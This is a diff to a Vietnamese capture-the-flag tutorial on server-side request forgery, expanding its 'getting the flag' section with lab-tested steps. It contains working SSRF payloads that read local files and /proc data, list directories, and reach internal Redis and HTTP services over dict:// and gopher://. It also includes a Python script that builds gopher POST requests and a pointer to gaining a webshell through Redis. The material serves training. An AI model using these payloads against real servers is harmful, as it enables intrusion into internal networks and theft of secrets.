@@ -6,7 +6,7 @@ Trong CTF, đầu bên kia cây cầu thường là: một trang quản trị ch
 
 ![Server làm cầu nối vào mạng nội bộ](hinh-anh/ssrf-noi-bo.svg)
 
-> **Môi trường đã chạy thử:** sáu client gửi request là Python `requests` 2.34 và `urllib` (Python 3.12), PHP 8.3 với `curl` (libcurl 8.14) và `file_get_contents`, `curl` dòng lệnh 8.14, Node.js 22 `fetch`. Dịch vụ nội bộ: Redis 6.2 và 8.12, PHP-FPM 8.3. Thêm curl từ 7.68 đến 8.4 cho phần PHP-FPM. Mọi kết quả trong bảng đều đã chạy, chỗ nào chưa thử sẽ ghi rõ.
+> **Môi trường đã chạy thử:** sáu client gửi request là Python `requests` 2.34 và `urllib` (Python 3.12), PHP 8.3 với `curl` (libcurl 8.14) và `file_get_contents`, `curl` dòng lệnh 8.14, Node.js 22 `fetch`. Dịch vụ nội bộ: Redis 6.2 và 8.12, PHP-FPM 8.3. Thêm curl từ 7.68 đến 8.4 cho phần PHP-FPM. Mọi kết quả trong bảng đều đã chạy, chỗ nào chưa thử sẽ ghi rõ. Mục [Lấy flag](#lấy-flag) chạy trên một lab cất flag thật ở tệp, ở một dịch vụ nội bộ và trong Redis.
 
 ## Mục lục
 
@@ -132,10 +132,13 @@ Mẫu mã dễ dính kiểu dòng đầu:
 from urllib.parse import urlparse
 import requests
 
-url = request.args["url"]
-if urlparse(url).hostname != "allowed.com":
-    abort(403)
-return requests.get(url).text
+
+@app.get("/fetch")
+def fetch():
+    url = request.args["url"]
+    if urlparse(url).hostname != "allowed.com":
+        abort(403)
+    return requests.get(url).text
 ```
 
 ## Vượt bằng chuyển hướng
@@ -178,7 +181,7 @@ url=file:///proc/self/environ
 url=file:///proc/self/cwd/app.py
 ```
 
-Danh sách tệp đáng đọc có ở [Path Traversal và LFI](../Path-Traversal-LFI/README.md#tệp-nên-đọc).
+Danh sách tệp đáng đọc có ở [Path Traversal và LFI](../Path-Traversal-LFI/README.md#tệp-nên-đọc). Client dựa trên curl còn **liệt kê được thư mục** bằng `file:///`, xem [Lấy flag](#bước-1-đọc-tệp-và-liệt-kê-thư-mục).
 
 ## Tấn công dịch vụ nội bộ bằng gopher://
 
@@ -356,9 +359,97 @@ Server gửi request nhưng không trả lại nội dung cho bạn:
 
 ## Lấy flag
 
-- **Trang chỉ cho phép localhost:** `/admin`, `/flag`, `/internal`, `/debug`, `/actuator/env` (Spring Boot), `/server-status` (Apache).
-- **Đọc tệp:** `file:///flag`, `file:///proc/self/environ`, rồi đọc mã nguồn để tìm vị trí flag.
-- **Lên RCE:** ghi webshell qua Redis 6, hoặc PHP-FPM khi server có curl cũ, rồi xem [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md).
+Bắt được server gọi `http://127.0.0.1/` mới là mở được cửa. Mục này đi tiếp tới flag theo bốn bước: đọc tệp, tìm dịch vụ nội bộ, vào trang và API nội bộ, rồi lấy dữ liệu trong Redis. Mọi dòng đã chạy qua một trang PHP 8.3 đưa thẳng URL của bạn cho `curl_exec` (libcurl 8.14). Trong máy có một dịch vụ PHP chỉ nghe ở `127.0.0.1:8080` (một trang flag và một API chỉ nhận POST), bên cạnh là một container Redis 6.2 cất flag trong khoá `flag`.
+
+### Bước 1: đọc tệp và liệt kê thư mục
+
+```text
+url=file:///flag.txt
+url=file:///
+url=file:///proc/self/mountinfo
+```
+
+Với client dựa trên curl, `file:///` trỏ vào một **thư mục** sẽ trả về danh sách tệp trong đó, mỗi tên một dòng. Kết quả thử: `sbin tmp etc ... flag_mount_51d3.txt start.sh internal flag.txt flag_7c1e9a2b.txt`, lộ ngay cả tệp flag tên ngẫu nhiên. Client khác thì không được như vậy:
+
+| Client | Trỏ `file:///` vào thư mục `/` |
+|---|---|
+| PHP `curl_exec`, lệnh `curl` | **Trả về danh sách tệp** |
+| Java `new URL("file:///")` | **Trả về danh sách tệp** |
+| PHP `file_get_contents` | Thất bại |
+| Python `urllib` | Lỗi `Is a directory` |
+
+Biến môi trường thì đọc `file:///proc/self/environ` (dưới Apache bị `Permission denied`, lý do ở [trang LFI](../Path-Traversal-LFI/README.md#tệp-nên-đọc)).
+
+### Bước 2: tìm dịch vụ nội bộ
+
+| Đọc | Biết được gì | Kết quả thử |
+|---|---|---|
+| `file:///proc/net/tcp` | Các cổng đang nghe trên chính máy này (cột `st` bằng `0A`) | `0100007F:1F90`, tức `127.0.0.1:8080`. Cách đổi hex sang địa chỉ ở [trang LFI](../Path-Traversal-LFI/README.md#bước-2-tìm-tên-tệp-khi-không-liệt-kê-được-thư-mục) |
+| `file:///etc/hosts` | IP của chính máy, từ đó biết dải mạng nội bộ | `172.24.0.6` |
+| `file:///proc/net/arp` | IP các máy cùng mạng vừa liên lạc với máy này | Ba địa chỉ `172.24.0.x` |
+| `file:///start.sh` và các script khởi động | Dịch vụ phụ chạy kèm | Lộ lệnh `php -S 127.0.0.1:8080 -t /internal` |
+
+Docker Compose cho các container gọi nhau bằng **tên dịch vụ**, nên cứ đoán thẳng những tên quen: `redis`, `db`, `mysql`, `postgres`, `mongo`, `api`, `backend`, `internal`, `admin`. Trên lab, `dict://redis:6379/INFO` trả về `redis_version:6.2.24` ngay lần đầu.
+
+### Bước 3: trang và API nội bộ
+
+```text
+url=http://127.0.0.1:8080/
+url=http://127.0.0.1:8080/flag.php
+url=http://127.0.0.1:8080/api.php
+```
+
+Kết quả thử: trang chủ ghi `Trang quan tri noi bo: /flag.php, /api.php`, trang thứ hai trả flag, còn API trả `Chi nhan POST`. Các đường dẫn nội bộ hay gặp khác: `/admin`, `/flag`, `/internal`, `/debug`, `/actuator/env` (Spring Boot), `/server-status` (Apache).
+
+Dịch vụ chạy chung máy thì đọc luôn mã nguồn của nó để biết API cần gì: `file:///internal/api.php` cho thấy nó đọc thân request dạng JSON và chỉ trả flag khi có `{"hanh_dong":"lay_flag"}`.
+
+SSRF thường chỉ gửi được GET, nên POST phải tự viết bằng `gopher://`. Script dưới đây ghép request HTTP hoàn chỉnh, tự tính `Content-Length` theo byte, rồi in ra cả bản mã hoá thêm một lớp để dán vào tham số:
+
+```python
+import sys
+from urllib.parse import quote
+
+MAY = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1:8080"          # máy:cổng nội bộ
+DUONG_DAN = sys.argv[2] if len(sys.argv) > 2 else "/api.php"
+THAN = sys.argv[3] if len(sys.argv) > 3 else '{"hanh_dong":"lay_flag"}'
+KIEU = sys.argv[4] if len(sys.argv) > 4 else "application/json"     # hoặc application/x-www-form-urlencoded
+
+yeu_cau = (
+    f"POST {DUONG_DAN} HTTP/1.1\r\n"
+    f"Host: {MAY}\r\n"
+    f"Content-Type: {KIEU}\r\n"
+    f"Content-Length: {len(THAN.encode())}\r\n"
+    "Connection: close\r\n"
+    "\r\n"
+    f"{THAN}"
+)
+gopher = f"gopher://{MAY}/_" + quote(yeu_cau, safe="")
+print("URL gopher (mã hoá một lớp):")
+print(gopher)
+print()
+print("Dán vào tham số GET của trang bị SSRF (mã hoá thêm một lớp nữa):")
+print(quote(gopher, safe=""))
+```
+
+Chạy: `python gopher_post.py 127.0.0.1:8080 /api.php '{"hanh_dong":"lay_flag"}' application/json`, rồi dán dòng cuối vào sau `?url=`. Kết quả thử: trang trả về nguyên phản hồi của API, gồm cả các dòng header và `FLAG{...}` ở cuối. Gửi thân dạng form (`hanh_dong=lay_flag`) thì API trả `Thieu hanh_dong`, vì nó chỉ đọc JSON: đọc mã nguồn hoặc thông báo lỗi để chọn đúng `Content-Type`.
+
+### Bước 4: flag nằm trong Redis
+
+```text
+url=dict://redis:6379/GET:flag
+url=gopher://redis:6379/_KEYS%20*%0D%0AGET%20flag%0D%0AQUIT%0D%0A
+```
+
+Kết quả thử:
+
+- Dòng `dict://` in một dòng lỗi `-ERR Unknown subcommand ... 'libcurl'` trước (curl tự gửi thêm một lệnh chào), rồi mới đến `$20` và flag. Cứ mặc kệ dòng lỗi.
+- Dòng `gopher://` liệt kê mọi khoá (`session:9f3a`, `flag`) rồi in giá trị của `flag`. Chưa biết tên khoá thì chạy `KEYS *` trước, như dòng này.
+
+Gửi qua tham số của ứng dụng thì nhớ [mã hoá thêm một lần](#tấn-công-dịch-vụ-nội-bộ-bằng-gopher): `%20` thành `%2520`, `%0D%0A` thành `%250D%250A`. Lệnh `curl --data-urlencode "url=gopher://..."` tự làm việc này.
+
+### Khi vẫn chưa thấy flag
+
+Lên RCE bằng cách ghi webshell qua [Redis 6](#redis-cổng-6379) hoặc [PHP-FPM](#php-fpm-cổng-9000) khi server có curl cũ, rồi tìm flag theo [Tìm và lấy flag](../00-Phuong-Phap/09-Tim-Va-Lay-Flag.md).
 
 ## Luyện tập
 
